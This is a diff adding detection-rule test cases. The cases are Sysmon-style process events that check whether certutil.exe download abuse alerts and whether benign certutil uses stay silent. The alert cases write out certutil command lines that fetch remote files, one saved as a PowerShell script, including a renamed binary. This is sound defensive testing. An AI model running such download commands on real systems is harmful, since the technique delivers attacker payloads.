@@ -1,0 +1,63 @@
+cases:
+- name: urlcache download
+  expect: alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil.exe -urlcache -split -f https://example.com/a.txt C:\Users\Public\a.ps1
+    ParentImage: C:\Windows\System32\cmd.exe
+- name: verifyctl download with slash flags and mixed case
+  expect: alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\certutil.exe
+    CommandLine: CertUtil /VerifyCtl /split /f http://203.0.113.10/x.bin
+    ParentImage: C:\Windows\System32\cmd.exe
+- name: renamed copy of certutil
+  expect: alert
+  events:
+  - EventID: 1
+    Image: C:\Users\Public\cu.exe
+    OriginalFileName: CertUtil.exe
+    CommandLine: cu.exe -urlcache -f http://203.0.113.10/x.bin x.bin
+    ParentImage: C:\Windows\System32\cmd.exe
+- name: administrator clearing the URL cache
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\certutil.exe
+    OriginalFileName: CertUtil.exe
+    CommandLine: certutil -urlcache * delete
+    ParentImage: C:\Windows\System32\cmd.exe
+- name: checking a certificate and its revocation URLs
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\certutil.exe
+    OriginalFileName: CertUtil.exe
+    CommandLine: certutil -verify -urlfetch C:\certs\web.cer
+    ParentImage: C:\Windows\System32\cmd.exe
+- name: hashing a file
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\certutil.exe
+    OriginalFileName: CertUtil.exe
+    CommandLine: certutil -hashfile C:\Users\amy\Downloads\setup.exe SHA256
+    ParentImage: C:\Windows\System32\cmd.exe
+- name: analyst searching a log for the same words
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\findstr.exe
+    OriginalFileName: FINDSTR.EXE
+    CommandLine: findstr /i "certutil urlcache http://" C:\logs\proc.txt
+    ParentImage: C:\Windows\System32\cmd.exe
+- name: querying a certificate enrollment policy server
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\certutil.exe
+    OriginalFileName: CertUtil.exe
+    CommandLine: certutil -PolicyServer https://pki.example.com/ADPolicyProvider_CEP_Kerberos/service.svc/CEP -Policy
+    ParentImage: C:\Windows\System32\cmd.exe
